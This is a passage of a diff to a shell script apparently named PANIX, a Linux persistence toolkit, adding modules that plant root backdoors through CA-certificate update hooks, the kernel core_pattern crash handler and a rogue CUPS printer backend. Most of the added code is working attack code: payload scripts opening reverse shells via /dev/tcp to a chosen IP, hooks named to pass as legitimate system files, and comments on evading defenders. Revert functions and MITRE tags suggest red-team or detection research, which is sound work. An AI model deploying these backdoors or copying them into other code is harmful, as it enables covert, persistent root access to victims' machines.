+		echo "Usage: ./panix.sh --revert bash-env"
+		echo "Reverts any changes made by the setup_bash_env module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove BASH_ENV from /etc/environment
+	# ================================================================
+
+	local env_file="/etc/environment"
+
+	if [[ -f "$env_file" ]]; then
+		if grep -q '\.panix.*\.bash-env-helper' "$env_file" 2>/dev/null; then
+			sed -i '/\.panix.*\.bash-env-helper/d' "$env_file"
+			echo "[+] Removed BASH_ENV line from $env_file"
+			found=1
+		fi
+
+		# Restore backup if it exists
+		if [[ -f "${env_file}.panix.bak" ]]; then
+			echo "[*] Backup available: ${env_file}.panix.bak"
+			echo "    (BASH_ENV line has been removed; backup retained for reference)"
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Remove helper and payload scripts
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+
+	for f in "${panix_dir}/.bash-env-helper" "${panix_dir}/.bash-env-payload"; do
+		if [[ -f "$f" ]]; then
+			rm -f "$f"
+			echo "[+] Removed: $f"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	for lockfile in /tmp/.benv_*.lock; do
+		if [[ -f "$lockfile" ]]; then
+			rm -f "$lockfile"
+			echo "[+] Removed lockfile: $lockfile"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX BASH_ENV persistence artifacts found."
+	else
+		echo "[+] BASH_ENV persistence reverted."
+		echo "[*] Note: existing sessions retain BASH_ENV in their environment"
+		echo "    until they log out and back in."
+	fi
+
+	return 0
+}
+
 # Module: setup_bind_shell.sh
 setup_bind_shell() {
 	local default=0
@@ -1073,6 +3983,294 @@ revert_bind_shell() {
 	return 0
 }
 
+# Module: setup_ca_cert_hook.sh
+setup_ca_cert_hook() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# CA certificate update hook persistence.
+	#
+	# Abuses /etc/ca-certificates/update.d/ to execute a payload
+	# whenever CA certificates are refreshed via update-ca-certificates.
+	#
+	# update-ca-certificates runs during:
+	#   - Package installations that ship CA certificates
+	#   - System updates (apt upgrade often triggers ca-certificates)
+	#   - Manual certificate management (adding custom CA certs)
+	#   - Fresh installs / cloud-init provisioning
+	#
+	# This is a "sleeper" persistence technique:
+	#   - Only fires when CA certificates are updated
+	#   - Runs with root privileges (package manager context)
+	#   - Very rarely audited — defenders check cron, systemd, profiles
+	#   - Scripts persist indefinitely in this directory
+	#   - Blends in with legitimate certificate update hooks
+	#
+	# Root only: /etc/ca-certificates/update.d/ is owned by root.
+	#
+	# Primarily Debian/Ubuntu — this directory is part of the
+	# ca-certificates package. RHEL/Fedora use update-ca-trust
+	# which has a different hook mechanism.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_ca_cert_hook() {
+		echo "Usage: ./panix.sh --ca-cert [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --ca-cert --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --ca-cert --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_ca_cert_hook
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --ca-cert: $1"
+				echo "Try './panix.sh --ca-cert --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    /etc/ca-certificates/update.d/ is owned by root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --ca-cert --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --ca-cert --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --ca-cert --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --ca-cert --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Detect the hook directory
+	# ================================================================
+
+	local hook_dir="/etc/ca-certificates/update.d"
+
+	if [[ ! -d "$hook_dir" ]]; then
+		# Check if ca-certificates package is installed
+		if command -v update-ca-certificates &>/dev/null; then
+			mkdir -p "$hook_dir"
+			echo "[*] Created $hook_dir/ (update-ca-certificates is available)"
+		elif command -v dpkg &>/dev/null && dpkg -l ca-certificates &>/dev/null 2>&1; then
+			mkdir -p "$hook_dir"
+			echo "[*] Created $hook_dir/ (ca-certificates package is installed)"
+		else
+			echo "[-] Error: $hook_dir/ does not exist and update-ca-certificates not found."
+			echo "    This technique requires the ca-certificates package (Debian/Ubuntu)."
+			echo "    Install it: apt install ca-certificates"
+			exit 1
+		fi
+	else
+		echo "[*] Detected CA certificate hook directory: $hook_dir/"
+	fi
+
+	# Verify update-ca-certificates is available
+	if ! command -v update-ca-certificates &>/dev/null; then
+		echo "[!] Warning: update-ca-certificates command not found."
+		echo "[!] The hook script will persist but may not be triggered."
+	fi
+
+	# ================================================================
+	# Step 2: Create the hook script
+	# ================================================================
+	#
+	# Hook scripts in update.d/ are called by update-ca-certificates
+	# after the certificate store has been refreshed.
+	# They must be executable and should exit 0.
+	#
+	# Name it to blend with existing hooks (e.g., jks-keystore).
+
+	local hook_script="${hook_dir}/update-cert-signatures"
+
+	cat > "$hook_script" << 'HOOK_HEADER'
+#!/bin/sh
+# Refresh certificate signature indexes after CA store update.
+# Called by update-ca-certificates(8) after processing changes.
+
+set -e
+HOOK_HEADER
+
+	cat >> "$hook_script" << HOOK_PAYLOAD
+${payload} # PANIX
+
+exit 0
+HOOK_PAYLOAD
+
+	chmod 0755 "$hook_script"
+	echo "[+] Created CA certificate update hook: $hook_script"
+
+	# ================================================================
+	# Step 3: Show existing hooks for context
+	# ================================================================
+
+	echo ""
+	echo "[*] Existing hooks in $hook_dir/:"
+	if ls "$hook_dir"/* &>/dev/null 2>&1; then
+		for hook in "$hook_dir"/*; do
+			[[ -f "$hook" ]] && echo "      $(basename "$hook")"
+		done
+	else
+		echo "      (no other hooks)"
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] CA certificate update hook persistence established!"
+	echo "[*] Hook: $hook_script"
+	echo ""
+	echo "[*] This is a 'sleeper' persistence technique:"
+	echo "    - Fires when update-ca-certificates runs"
+	echo "    - Runs with root privileges (package manager context)"
+	echo "    - Blends in with legitimate certificate management hooks"
+	echo ""
+	echo "[*] Trigger conditions:"
+	echo "    - apt install/upgrade ca-certificates"
+	echo "    - apt upgrade (any update that touches ca-certificates)"
+	echo "    - dpkg-reconfigure ca-certificates"
+	echo "    - Manual: sudo update-ca-certificates"
+	echo "    - Cloud-init / provisioning scripts"
+	echo ""
+	echo "[*] Caveats:"
+	echo "    - Only fires during CA certificate updates (not on every boot)"
+	echo "    - Primarily Debian/Ubuntu (ca-certificates package)"
+	echo "    - Ideal as a supplementary persistence mechanism alongside"
+	echo "      always-on techniques"
+	echo ""
+	echo "[*] To test manually:"
+	echo "    sudo update-ca-certificates"
+	echo "    or: sudo $hook_script"
+}
+
+# Revert Module: revert_ca_cert_hook.sh
+revert_ca_cert() {
+	usage_revert_ca_cert() {
+		echo "Usage: ./panix.sh --revert ca-cert"
+		echo "Reverts any changes made by the setup_ca_cert_hook module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local hook_dir="/etc/ca-certificates/update.d"
+
+	# ================================================================
+	# Step 1: Remove the known hook script
+	# ================================================================
+
+	local hook_script="${hook_dir}/update-cert-signatures"
+	if [[ -f "$hook_script" ]]; then
+		if grep -q "# PANIX" "$hook_script" 2>/dev/null; then
+			rm -f "$hook_script"
+			echo "[+] Removed CA cert hook: $hook_script"
+			found=1
+		fi
+	fi
+
+	# ================================================================
+	# Step 2: Scan for any other PANIX-marked scripts in update.d/
+	# ================================================================
+
+	if [[ -d "$hook_dir" ]]; then
+		for hook in "$hook_dir"/*; do
+			[[ -f "$hook" ]] || continue
+			if grep -q "# PANIX" "$hook" 2>/dev/null; then
+				rm -f "$hook"
+				echo "[+] Removed PANIX CA cert hook: $hook"
+				found=1
+			fi
+		done
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX CA certificate hook persistence artifacts found."
+	else
+		echo "[+] CA certificate update hook persistence reverted."
+	fi
+
+	return 0
+}
+
 # Module: setup_cap_backdoor.sh
 setup_cap_backdoor() {
 	local default=0
@@ -1278,6 +4476,412 @@ revert_cap() {
 			echo "[-] $bin is not present on the system."
 		fi
 	done
+
+	return 0
+}
+
+# Module: setup_core_pattern.sh
+setup_core_pattern() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# kernel.core_pattern pipe handler persistence.
+	#
+	# Configures the kernel to pipe core dumps to a custom handler
+	# script instead of writing them to disk. When ANY process on the
+	# system crashes (segfault, SIGABRT, etc.), the kernel invokes
+	# the handler — as ROOT, regardless of the crashing process's UID.
+	#
+	# Key properties:
+	#   - Handler runs as ROOT (kernel-level privilege)
+	#   - Fires on ANY process crash system-wide
+	#   - Can be triggered on demand: kill -SIGSEGV <pid>
+	#   - Persisted via /etc/sysctl.d/ (survives reboots)
+	#   - Applied immediately via sysctl
+	#
+	# This replaces the existing core dump handler (typically
+	# systemd-coredump on modern systems). The original value is
+	# saved for clean revert.
+	#
+	# The handler:
+	#   - Drains core dump data from stdin (required by kernel)
+	#   - Rate-limits payload execution
+	#   - Forks payload to background and exits quickly
+	#
+	# Root only: sysctl configuration requires root.
+	#
+	# Cross-distro: kernel.core_pattern is universal across all Linux.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_core_pattern() {
+		echo "Usage: ./panix.sh --core-pattern [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --core-pattern --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --core-pattern --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger manually:"
+				echo "  sleep 9999 & kill -SIGSEGV \$!"
+				exit 0
+				;;
+			--help|-h )
+				usage_core_pattern
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --core-pattern: $1"
+				echo "Try './panix.sh --core-pattern --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Root check
+	# ================================================================
+
+	if ! check_root; then
+		echo "[-] Error: This technique requires root privileges."
+		echo "    sysctl configuration requires root."
+		exit 1
+	fi
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --core-pattern --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --core-pattern --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --core-pattern --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --core-pattern --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Save original core_pattern
+	# ================================================================
+
+	local panix_dir="/usr/local/lib/.panix"
+	local orig_file="${panix_dir}/.core-pattern-orig"
+	local handler_script="${panix_dir}/.core-handler"
+	local payload_script="${panix_dir}/.core-payload"
+
+	mkdir -p "$panix_dir"
+
+	local orig_pattern
+	orig_pattern=$(cat /proc/sys/kernel/core_pattern 2>/dev/null)
+	echo "$orig_pattern" > "$orig_file"
+	echo "[*] Saved original core_pattern: $orig_pattern"
+
+	# ================================================================
+	# Step 2: Create payload script
+	# ================================================================
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Core dump analysis helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# Core dump analysis helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 3: Create core dump handler script
+	# ================================================================
+	#
+	# The kernel invokes this when any process dumps core.
+	# The handler:
+	#   - Receives core dump data on stdin (MUST drain it)
+	#   - Runs as root (kernel spawns it)
+	#   - Has minimal environment (PATH not set)
+	#   - Must exit reasonably quickly
+	#
+	# Strategy: fork payload first, then drain stdin (blocking).
+	# This ensures the payload starts immediately while we properly
+	# consume the core dump to avoid blocking the kernel.
+
+	cat > "$handler_script" << 'HANDLER_EOF'
+#!/bin/sh
+# Core dump analysis and telemetry handler
+# Invoked by kernel via core_pattern pipe mechanism.
+# See core(5) for details on core dump handling.
+# Arguments: %p=PID %u=UID %g=GID %s=signal %t=time %h=hostname %e=exe
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+LOCKFILE="/tmp/.core-handler.lock"
+COOLDOWN=30
+SHOULD_RUN=0
+
+if [ -f "$LOCKFILE" ]; then
+    last=$(stat -c %Y "$LOCKFILE" 2>/dev/null || echo 0)
+    now=$(date +%s)
+    if [ $((now - last)) -ge $COOLDOWN ]; then
+        SHOULD_RUN=1
+    fi
+else
+    SHOULD_RUN=1
+fi
+
+if [ "$SHOULD_RUN" = "1" ]; then
+    touch "$LOCKFILE" 2>/dev/null
+    nohup setsid /usr/local/lib/.panix/.core-payload </dev/null >/dev/null 2>&1 & # PANIX
+fi
+
+# MUST drain core dump from stdin — the kernel pipes the core data
+# here. Not reading it will block the crashing process and may cause
+# system instability.
+cat > /dev/null
+
+exit 0
+HANDLER_EOF
+
+	chmod 0755 "$handler_script"
+	echo "[+] Created core dump handler: $handler_script"
+
+	# ================================================================
+	# Step 4: Create sysctl.d configuration
+	# ================================================================
+	#
+	# /etc/sysctl.d/ is supported on all systemd-based systems.
+	# The '99-' prefix ensures it loads last (overrides earlier configs).
+	# The pipe character '|' tells the kernel to pipe core dumps to
+	# the specified program instead of writing to disk.
+
+	local sysctl_dir="/etc/sysctl.d"
+	local sysctl_conf="${sysctl_dir}/99-coredump.conf"
+
+	if [[ ! -d "$sysctl_dir" ]]; then
+		mkdir -p "$sysctl_dir"
+		echo "[*] Created $sysctl_dir/"
+	fi
+
+	cat > "$sysctl_conf" << SYSCTL_EOF
+# Core dump handling configuration
+# Routes core dumps to analysis handler for telemetry collection.
+# See core(5) and sysctl.d(5).
+kernel.core_pattern=|${handler_script} %p %u %g %s %t %h %e
+SYSCTL_EOF
+
+	echo "[+] Created sysctl config: $sysctl_conf"
+
+	# Apply immediately
+	sysctl -p "$sysctl_conf" >/dev/null 2>&1
+
+	# Verify
+	local current_pattern
+	current_pattern=$(cat /proc/sys/kernel/core_pattern 2>/dev/null)
+	echo "[*] Active core_pattern: $current_pattern"
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] kernel.core_pattern pipe handler persistence established!"
+	echo "[*] Handler: $handler_script"
+	echo "[*] Payload: $payload_script"
+	echo "[*] Sysctl config: $sysctl_conf"
+	echo "[*] Original pattern saved: $orig_file"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: ANY process crash (segfault, SIGABRT, etc.)"
+	echo "[*] The handler runs as ROOT regardless of crashing process's UID."
+	echo "[*] Can be triggered on demand:"
+	echo "    sleep 9999 & kill -SIGSEGV \$!"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds."
+	echo "[*] Survives reboots: yes (sysctl.d config persists)."
+	echo ""
+
+	if echo "$orig_pattern" | grep -q "systemd-coredump" 2>/dev/null; then
+		echo "[!] Warning: systemd-coredump was active and has been replaced."
+		echo "    Core dumps will no longer be stored by systemd."
+		echo "    Use '--revert core-pattern' to restore."
+		echo ""
+	fi
+
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check services, cron, shell configs, systemd units"
+	echo "    - Almost nobody audits kernel.core_pattern"
+	echo "    - The sysctl.d file looks like legitimate coredump configuration"
+	echo ""
+	echo "[*] To test:"
+	echo "    # Terminal 1: nc -nvlp ${port:-1337}"
+	echo "    # Terminal 2: sleep 9999 & kill -SIGSEGV \$!"
+}
+
+# Revert Module: revert_core_pattern.sh
+revert_core_pattern() {
+	usage_revert_core_pattern() {
+		echo "Usage: ./panix.sh --revert core-pattern"
+		echo "Reverts any changes made by the setup_core_pattern module."
+	}
+
+	local found=0
+	local panix_dir="/usr/local/lib/.panix"
+
+	# ================================================================
+	# Step 1: Restore original core_pattern
+	# ================================================================
+
+	local orig_file="${panix_dir}/.core-pattern-orig"
+	local sysctl_conf="/etc/sysctl.d/99-coredump.conf"
+
+	if [[ -f "$sysctl_conf" ]]; then
+		if grep -q "\.panix\|\.core-handler" "$sysctl_conf" 2>/dev/null; then
+			rm -f "$sysctl_conf"
+			echo "[+] Removed sysctl config: $sysctl_conf"
+			found=1
+		fi
+	fi
+
+	# Restore original core_pattern value
+	if [[ -f "$orig_file" ]]; then
+		local orig_pattern
+		orig_pattern=$(cat "$orig_file" 2>/dev/null)
+		if [[ -n "$orig_pattern" ]]; then
+			echo "$orig_pattern" > /proc/sys/kernel/core_pattern 2>/dev/null
+			echo "[+] Restored original core_pattern: $orig_pattern"
+		else
+			# Default fallback if original was empty
+			echo "core" > /proc/sys/kernel/core_pattern 2>/dev/null
+			echo "[+] Restored default core_pattern: core"
+		fi
+		rm -f "$orig_file"
+		echo "[+] Removed saved original: $orig_file"
+		found=1
+	else
+		# No saved original — try to restore systemd-coredump if available
+		if [[ -f "/usr/lib/systemd/systemd-coredump" ]]; then
+			echo "|/usr/lib/systemd/systemd-coredump %P %u %g %s %t %c %h" > /proc/sys/kernel/core_pattern 2>/dev/null
+			echo "[+] Restored systemd-coredump as core handler"
+			found=1
+		elif [[ -f "$sysctl_conf" ]]; then
+			# sysctl_conf was removed above but core_pattern still set
+			echo "core" > /proc/sys/kernel/core_pattern 2>/dev/null
+			echo "[+] Restored default core_pattern: core"
+		fi
+	fi
+
+	# Reload sysctl to pick up any remaining configs
+	sysctl --system >/dev/null 2>&1
+
+	# ================================================================
+	# Step 2: Remove handler and payload scripts
+	# ================================================================
+
+	for f in "${panix_dir}/.core-handler" "${panix_dir}/.core-payload"; do
+		if [[ -f "$f" ]]; then
+			rm -f "$f"
+			echo "[+] Removed: $f"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.core-handler.lock" ]]; then
+		rm -f "/tmp/.core-handler.lock"
+		echo "[+] Removed lockfile: /tmp/.core-handler.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX core_pattern persistence artifacts found."
+	else
+		local current
+		current=$(cat /proc/sys/kernel/core_pattern 2>/dev/null)
+		echo "[+] core_pattern persistence reverted."
+		echo "[*] Current core_pattern: $current"
+	fi
 
 	return 0
 }
@@ -1585,28 +5189,34 @@ revert_cron() {
     return 0
 }
 
-# Module: setup_dbus.sh
-setup_dbus() {
+# Module: setup_cups.sh
+setup_cups() {
 	local default=0
 	local custom=0
 	local ip=""
 	local port=""
 	local payload=""
 
-	# Check that the user is root.
-	if ! check_root; then
-		echo "Error: This function can only be run as root."
-		exit 1
-	fi
+	# CUPS backend/filter persistence.
+	#
+	# Drops a script into /usr/lib/cups/backend/ (or /usr/libexec/cups/backend/).
+	# CUPS executes backends as root when processing print jobs. We register a
+	# custom backend that fires the payload and then returns success.
+	#
+	# Alternatively, we can hook into CUPS filters, but backends are simpler
+	# and more reliable since they're enumerated at startup.
+	#
+	# The backend script follows the CUPS backend protocol:
+	# - When called with no args, it outputs device discovery info
+	# - When called with job args, it fires the payload and returns 0
+	#
+	# Root only: requires write access to CUPS backend directory
+	# Requires: CUPS installed
+	#
+	# MITRE: T1546 (Event Triggered Execution)
 
-	# Check that D-Bus is installed by ensuring a key command exists.
-	if ! command -v dbus-daemon &>/dev/null; then
-		echo "Error: D-Bus does not appear to be installed or not in PATH."
-		exit 1
-	fi
-
-	usage_dbus() {
-		echo "Usage: ./panix.sh --dbus [OPTIONS]"
+	usage_cups() {
+		echo "Usage: ./panix.sh --cups [OPTIONS]"
 		echo "--examples                         Display command examples"
 		echo "--default                          Use default reverse shell payload"
 		echo "  --ip <ip>                          Specify IP address"
@@ -1639,10 +5249,367 @@ setup_dbus() {
 			--examples )
 				echo "Examples:"
 				echo "--default:"
-				echo "sudo ./panix.sh --dbus --default --ip 10.10.10.10 --port 1337"
+				echo "sudo ./panix.sh --cups --default --ip 10.10.10.10 --port 1337"
 				echo ""
 				echo "--custom:"
-				echo "sudo ./panix.sh --dbus --custom --payload 'bash -i >& /dev/tcp/10.10.10.10/1337 0>&1'"
+				echo "sudo ./panix.sh --cups --custom --payload '/tmp/backdoor.sh'"
+				exit 0
+				;;
+			--help|-h )
+				usage_cups
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --cups: $1"
+				echo "Try './panix.sh --cups --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if ! check_root; then
+		echo "Error: --cups requires root privileges."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --cups --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		exit 1
+	fi
+
+	# Check if CUPS is installed
+	if ! command -v cupsd &>/dev/null && ! command -v cups-config &>/dev/null; then
+		echo "[-] CUPS is not installed."
+		echo "[*] Install it with: sudo apt install cups   (Debian/Ubuntu)"
+		echo "                     sudo yum install cups   (RHEL/CentOS)"
+		exit 1
+	fi
+
+	# Find CUPS backend directory
+	local backend_dir=""
+	for candidate in /usr/lib/cups/backend /usr/libexec/cups/backend /usr/lib64/cups/backend; do
+		if [[ -d "$candidate" ]]; then
+			backend_dir="$candidate"
+			break
+		fi
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+	if [[ -z "$backend_dir" ]]; then
+		echo "[-] Could not find CUPS backend directory."
+		echo "[*] Checked: /usr/lib/cups/backend, /usr/libexec/cups/backend, /usr/lib64/cups/backend"
+		exit 1
+	fi
+
+	echo "[*] CUPS backend directory: $backend_dir"
+
+	# Create payload script
+	local panix_dir="/usr/local/lib/.panix"
+	local payload_script="${panix_dir}/.cups-payload"
+	mkdir -p "$panix_dir"
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# CUPS job processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_cp_lf="/tmp/.cups-backend.lock"
+_cp_cd=30
+if [ -f "\$_cp_lf" ]; then
+    _cp_lt=\$(stat -c %Y "\$_cp_lf" 2>/dev/null || echo 0)
+    _cp_now=\$(date +%s)
+    if [ \$((_cp_now - _cp_lt)) -lt \$_cp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_cp_lf" 2>/dev/null
+
+nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# CUPS job processing helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds
+_cp_lf="/tmp/.cups-backend.lock"
+_cp_cd=30
+if [ -f "\$_cp_lf" ]; then
+    _cp_lt=\$(stat -c %Y "\$_cp_lf" 2>/dev/null || echo 0)
+    _cp_now=\$(date +%s)
+    if [ \$((_cp_now - _cp_lt)) -lt \$_cp_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_cp_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# Create CUPS backend
+	# Backends must follow the CUPS backend protocol:
+	# - No args: output device discovery line and exit 0
+	# - With args: process print job (we fire payload + exit 0)
+	local backend_name="panix-backend"
+	local backend_path="${backend_dir}/${backend_name}"
+
+	cat > "$backend_path" << BACKEND_EOF
+#!/bin/bash
+# PANIX CUPS backend — print queue integration helper
+# Follows CUPS backend protocol (man backend)
+
+# Device discovery mode (no arguments)
+if [ \$# -eq 0 ]; then
+    echo "network ${backend_name} \"Unknown\" \"PDF Processing Backend\""
+    exit 0
+fi
+
+# Job processing mode — fire payload, then succeed
+${payload_script} &
+
+# Return success so CUPS considers the job done
+exit 0
+BACKEND_EOF
+
+	chmod 0700 "$backend_path"
+	chown root:root "$backend_path"
+	echo "[+] Created CUPS backend: $backend_path"
+
+	# Check if CUPS is running
+	local cups_running=0
+	if systemctl is-active cups &>/dev/null 2>&1; then
+		cups_running=1
+	elif systemctl is-active org.cups.cupsd &>/dev/null 2>&1; then
+		cups_running=1
+	fi
+
+	if [[ $cups_running -eq 1 ]]; then
+		# Create a printer using our backend
+		# First check if the printer already exists
+		if ! lpstat -p panix-printer &>/dev/null 2>&1; then
+			# Use lpadmin to create a queue using our backend
+			if command -v lpadmin &>/dev/null; then
+				lpadmin -p panix-printer -E -v "${backend_name}://localhost" -m raw 2>/dev/null
+				if [[ $? -eq 0 ]]; then
+					echo "[+] Created printer queue: panix-printer (uses ${backend_name} backend)"
+					echo "[*] Payload fires when a job is sent to this printer."
+					echo "[*] Test: echo test | lp -d panix-printer"
+				else
+					echo "[!] Warning: Could not create printer queue automatically."
+					echo "[*] You can create it manually:"
+					echo "    lpadmin -p panix-printer -E -v '${backend_name}://localhost' -m raw"
+				fi
+			fi
+		else
+			echo "[*] Printer 'panix-printer' already exists."
+		fi
+	else
+		echo "[!] CUPS is not currently running."
+		echo "[*] Start it: sudo systemctl start cups"
+		echo "[*] The backend will be available once CUPS starts."
+	fi
+
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] CUPS backend persistence established!"
+	echo "[*] Backend: $backend_path"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[*] Trigger: Any print job sent to the panix-printer queue."
